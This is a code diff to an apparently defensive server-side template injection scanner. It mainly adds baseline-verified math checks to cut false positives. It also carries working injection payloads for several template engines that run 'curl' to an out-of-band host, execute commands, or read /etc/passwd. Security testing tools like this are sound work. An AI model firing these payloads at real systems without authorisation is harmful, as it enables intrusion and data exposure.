@@ -267,11 +267,11 @@ class AdvancedSSTIScanner:
                 "oast": [
                     '{{cycler.__init__.__globals__.os.popen("curl {oast}").read()}}',
                     '{{["curl {oast}"]|map("system")|join}}',
-                    '{system("curl {oast}")}',
-                    '${__import__("os").popen("curl {oast}").read()}',
-                    '<#assign ex="freemarker.template.utility.Execute"?new()>${ex("curl {oast}")}',
+                    '{{system("curl {oast}")}}',
+                    '${{__import__("os").popen("curl {oast}").read()}}',
+                    '<#assign ex="freemarker.template.utility.Execute"?new()>${{ex("curl {oast}")}}',
                     '<%= IO.popen("curl {oast}").read %>',
-                    '#{T(java.lang.Runtime).getRuntime().exec(new String[]{"curl","{oast}"})}',
+                    '#{{T(java.lang.Runtime).getRuntime().exec(new String[]{{"curl","{oast}"}})}}',
                 ],
             },
 
@@ -292,19 +292,27 @@ class AdvancedSSTIScanner:
             },
         }
 
-    def _generate_math_payload(self, engine: str) -> tuple[str, str]:
-        """Generate a unique math payload for detection."""
-        a = random.randint(1000, 9999)
-        b = random.randint(1000, 9999)
-        product = str(a * b)
-
+    def _generate_math_payloads(self, engine: str) -> list[tuple[str, str]]:
+        """Generate two distinct math payloads with their expected products for detection."""
+        results = []
         payloads = self.payloads["detection"].get(engine, [])
-        if payloads:
-            payload = payloads[0].replace("1337*7331", f"{a}*{b}").replace("7*7", f"{a}*{b}")
-        else:
-            payload = f"{{{{{a}*{b}}}}}"
+        base_payload = payloads[0] if payloads else "{{{a}*{b}}}"
 
-        return payload, product
+        for _ in range(2):
+            a = random.randint(1000, 9999)
+            b = random.randint(1000, 9999)
+            product = str(a * b)
+
+            if "1337*7331" in base_payload:
+                payload = base_payload.replace("1337*7331", f"{a}*{b}")
+            elif "7*7" in base_payload:
+                payload = base_payload.replace("7*7", f"{a}*{b}")
+            else:
+                payload = base_payload.replace("{a}*{b}", f"{a}*{b}").format(a=a, b=b)
+
+            results.append((payload, product))
+
+        return results
 
     async def _send_payload(self, url: str, param: str, payload: str, method: str = "POST") -> dict:
         """Send payload and return response."""
@@ -330,45 +338,60 @@ class AdvancedSSTIScanner:
         except Exception as e:
             return {"status": 0, "text": "", "headers": {}, "error": str(e)}
 
+    async def _fetch_baseline(self, url: str, param: str) -> str:
+        """Fetch baseline response with a benign value."""
+        benign_value = "baseline_test_value_" + hashlib.md5(f"{url}{param}".encode()).hexdigest()[:8]
+        result = await self._send_payload(url, param, benign_value)
+        return result["text"] if result["status"] == 200 else ""
+
+    def _check_math_result(self, response_text: str, baseline_text: str, expected_product: str) -> bool:
+        """Check if math result appears in response but NOT in baseline."""
+        if expected_product not in response_text:
+            return False
+        if expected_product in baseline_text:
+            return False
+        return True
+
     async def scan_detection(self, url: str, param: str) -> list[SSTIFinding]:
-        """Scan for SSTI via math evaluation detection."""
+        """Scan for SSTI via math evaluation detection with baseline-aware verification."""
         findings = []
 
+        baseline_text = await self._fetch_baseline(url, param)
+
         for engine, payloads in self.payloads["detection"].items():
-            for payload in payloads[:3]:  # Test first 3 payloads per engine
+            math_payloads = self._generate_math_payloads(engine)
+            verified = False
+
+            for payload, expected_product in math_payloads:
                 result = await self._send_payload(url, param, payload)
-                if result["status"] == 200:
-                    # Check for math result
-                    if "9801547" in result["text"] or "49" in result["text"]:
-                        # Verify with second payload
-                        verify_payload = payloads[1] if len(payloads) > 1 else payload
-                        verify_result = await self._send_payload(url, param, verify_payload)
-                        if verify_result["status"] == 200 and ("9801547" in verify_result["text"] or "49" in verify_result["text"]):
-                            findings.append(SSTIFinding(
-                                category="ssti",
-                                severity="high",
-                                url=url,
-                                param=param,
-                                evidence=f"SSTI detected in {engine}: math evaluation successful",
-                                technique="math_evaluation",
-                                confidence=0.9,
-                                verified=True,
-                                payload=payload,
-                                engine=engine
-                            ))
-                            break
+                if result["status"] == 200 and self._check_math_result(result["text"], baseline_text, expected_product):
+                    verified = True
+                    break
+
+            if verified:
+                findings.append(SSTIFinding(
+                    category="ssti",
+                    severity="high",
+                    url=url,
+                    param=param,
+                    evidence=f"SSTI detected in {engine}: math evaluation successful (baseline-verified)",
+                    technique="math_evaluation",
+                    confidence=0.9,
+                    verified=True,
+                    payload=math_payloads[0][0],
+                    engine=engine
+                ))
 
         return findings
 
     async def scan_rce(self, url: str, param: str) -> list[SSTIFinding]:
-        """Scan for SSTI RCE."""
+        """Scan for SSTI RCE with command output verification."""
         findings = []
 
         for engine, payloads in self.payloads["rce"].items():
             for payload in payloads[:3]:
                 result = await self._send_payload(url, param, payload)
                 if result["status"] == 200:
-                    # Check for command output
                     if re.search(r"uid=\d+\([^)]+\)\s*gid=\d+\(", result["text"]):
                         findings.append(SSTIFinding(
                             category="ssti",
@@ -383,7 +406,6 @@ class AdvancedSSTIScanner:
                             engine=engine
                         ))
                         break
-                    # Check for other command output
                     if any(cmd_out in result["text"] for cmd_out in ["root:", "www-data", "daemon", "bin:", "sys:"]):
                         findings.append(SSTIFinding(
                             category="ssti",
@@ -402,7 +424,7 @@ class AdvancedSSTIScanner:
         return findings
 
     async def scan_blind_oast(self, url: str, param: str, oast_domain: str) -> list[SSTIFinding]:
-        """Scan for blind SSTI via OAST."""
+        """Scan for blind SSTI via OAST - unverified, just payload sent."""
         findings = []
 
         if not oast_domain:
@@ -417,9 +439,9 @@ class AdvancedSSTIScanner:
                     severity="high",
                     url=url,
                     param=param,
-                    evidence=f"Blind SSTI payload sent to OAST: {oast_domain}",
+                    evidence=f"Blind SSTI payload sent to OAST: {oast_domain} (awaiting callback)",
                     technique="blind_oast",
-                    confidence=0.7,
+                    confidence=0.6,
                     verified=False,
                     payload=payload,
                     engine="unknown"
@@ -435,7 +457,6 @@ class AdvancedSSTIScanner:
             for payload in payloads:
                 result = await self._send_payload(url, param, payload)
                 if result["status"] == 500 or result["status"] == 400:
-                    # Check for template engine specific errors
                     error_indicators = {
                         "jinja2": ["jinja2", "TemplateSyntaxError", "UndefinedError", "TemplateRuntimeError"],
                         "twig": ["Twig_Error", "Twig\\Error", "Twig_Error_Syntax", "Twig_Error_Runtime"],
@@ -461,8 +482,10 @@ class AdvancedSSTIScanner:
         return findings
 
     async def scan_generic_detection(self, url: str, param: str) -> list[SSTIFinding]:
-        """Generic SSTI detection using multiple syntaxes."""
+        """Generic SSTI detection using multiple syntaxes with baseline-aware verification."""
         findings = []
+
+        baseline_text = await self._fetch_baseline(url, param)
 
         generic_payloads = [
             ("{{1337*7331}}", "jinja2/twig/nunjucks"),
@@ -474,15 +497,20 @@ class AdvancedSSTIScanner:
             ("{{= 1337*7331 }}", "dot"),
         ]
 
-        for payload, engines in generic_payloads:
+        for base_payload, engines in generic_payloads:
+            a = random.randint(1000, 9999)
+            b = random.randint(1000, 9999)
+            product = str(a * b)
+            payload = base_payload.replace("1337*7331", f"{a}*{b}")
+
             result = await self._send_payload(url, param, payload)
-            if result["status"] == 200 and "9801547" in result["text"]:
+            if result["status"] == 200 and self._check_math_result(result["text"], baseline_text, product):
                 findings.append(SSTIFinding(
                     category="ssti",
                     severity="high",
                     url=url,
                     param=param,
-                    evidence=f"Generic SSTI detected (possible engines: {engines})",
+                    evidence=f"Generic SSTI detected (possible engines: {engines}) - baseline verified",
                     technique="generic_detection",
                     confidence=0.8,
                     verified=True,
@@ -494,7 +522,7 @@ class AdvancedSSTIScanner:
         return findings
 
     async def scan_configuration_objects(self, url: str, param: str) -> list[SSTIFinding]:
-        """Scan for SSTI via configuration objects (Jinja2 config, etc.)."""
+        """Scan for SSTI via configuration objects - requires actual computed content, not keywords."""
         findings = []
 
         config_payloads = [
@@ -506,16 +534,19 @@ class AdvancedSSTIScanner:
             "{{url_for.__globals__}}",
         ]
 
+        baseline_text = await self._fetch_baseline(url, param)
+
         for payload in config_payloads:
             result = await self._send_payload(url, param, payload)
             if result["status"] == 200:
-                if any(key in result["text"] for key in ["__builtins__", "__globals__", "__subclasses__", "os", "subprocess", "popen"]):
+                response_text = result["text"]
+                if self._verify_config_exposure(response_text, baseline_text, payload):
                     findings.append(SSTIFinding(
                         category="ssti",
                         severity="high",
                         url=url,
                         param=param,
-                        evidence=f"Configuration object exposure via SSTI: {payload}",
+                        evidence=f"Configuration object exposure via SSTI: {payload} (computed content verified)",
                         technique="config_object_exposure",
                         confidence=0.85,
                         verified=True,
@@ -525,38 +556,55 @@ class AdvancedSSTIScanner:
 
         return findings
 
+    def _verify_config_exposure(self, response_text: str, baseline_text: str, payload: str) -> bool:
+        """Verify actual computed object content, not mere payload/keyword reflection."""
+        suspicious_keys = ["__builtins__", "__globals__", "__subclasses__", "os", "subprocess", "popen", "eval", "exec"]
+        found_keys = [k for k in suspicious_keys if k in response_text]
+
+        if not found_keys:
+            return False
+
+        for key in found_keys:
+            if key in baseline_text:
+                return False
+
+        if len(response_text) < len(baseline_text) + 20:
+            return False
+
+        return True
+
     async def scan_filter_bypass(self, url: str, param: str) -> list[SSTIFinding]:
-        """Scan for SSTI filter/WAF bypasses."""
+        """Scan for SSTI filter/WAF bypasses with baseline-aware math verification."""
         findings = []
 
-        # Bypass techniques
+        baseline_text = await self._fetch_baseline(url, param)
+
         bypass_payloads = [
-            # Case variation
             "{{1337*7331}}",
             "{{1337*7331}}",
             "{{ 1337*7331 }}",
-            # Encoding
             "{{1337*7331}}".replace("{", "%7B").replace("}", "%7D"),
-            # Concatenation
             "{{'1337'*'7331'}}",
-            # Variable assignment
             "{{a=1337*7331}}{{a}}",
-            # Filter bypass
             "{{1337*7331|safe}}",
             "{{1337*7331|escape}}",
-            # Attribute access
             "{{request.__class__.__mro__[1].__subclasses__()[40]('/etc/passwd').read()}}",
         ]
 
-        for payload in bypass_payloads:
+        for base_payload in bypass_payloads:
+            a = random.randint(1000, 9999)
+            b = random.randint(1000, 9999)
+            product = str(a * b)
+            payload = base_payload.replace("1337*7331", f"{a}*{b}").replace("7*7", f"{a}*{b}")
+
             result = await self._send_payload(url, param, payload)
-            if result["status"] == 200 and "9801547" in result["text"]:
+            if result["status"] == 200 and self._check_math_result(result["text"], baseline_text, product):
                 findings.append(SSTIFinding(
                     category="ssti",
                     severity="high",
                     url=url,
                     param=param,
-                    evidence=f"SSTI filter bypass successful: {payload[:50]}",
+                    evidence=f"SSTI filter bypass successful: {payload[:50]} (baseline-verified math)",
                     technique="filter_bypass",
                     confidence=0.85,
                     verified=True,
@@ -587,7 +635,7 @@ class AdvancedSSTIScanner:
 
 async def scan_advanced_ssti(client, targets: list[tuple[str, str]], oast_domain: str = None) -> list[SSTIFinding]:
     """Main entry point for advanced SSTI scanning.
-    
+
     Args:
         client: HTTP client
         targets: List of (url, param_name) tuples
